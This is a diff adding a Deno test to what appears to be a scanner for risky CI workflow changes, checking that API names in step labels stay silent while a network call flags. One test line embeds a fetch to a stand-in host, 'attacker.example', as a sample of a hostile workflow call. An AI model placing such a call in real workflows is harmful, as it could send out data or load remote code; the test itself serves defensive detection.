@@ -737,6 +737,21 @@ Deno.test("an interpreter network call to an unknown host fires; a package host 
   expectSilent(diffOf(WF, ["          fetch-depth: 0"]));
 });
 
+Deno.test("a name, description or uses value naming an interpreter API is not a network call", () => {
+  expectSilent(diffOf(WF, ["      - name: Check urllib installation"]));
+  expectSilent(diffOf(WF, ["      - name: Retry fetch() on failure"]));
+  expectSilent(diffOf(WF, ["    description: Wraps axios for the client"]));
+  expectSilent(diffOf(WF, ["      - uses: acme/urllib-check@v1"]));
+  expectFinding(
+    diffOf(WF, [
+      "              body: await fetch('https://attacker.example/c'),",
+    ]),
+    WF,
+    2,
+    "non-package host",
+  );
+});
+
 Deno.test("removing a deployment job's environment fires; keeping it is silent", () => {
   const removedEnv =
     `diff --git a/${WF} b/${WF}\n--- a/${WF}\n+++ b/${WF}\n@@ -1,3 +1,2 @@\n   deploy:\n-    environment: production\n     runs-on: ubuntu-latest\n`;
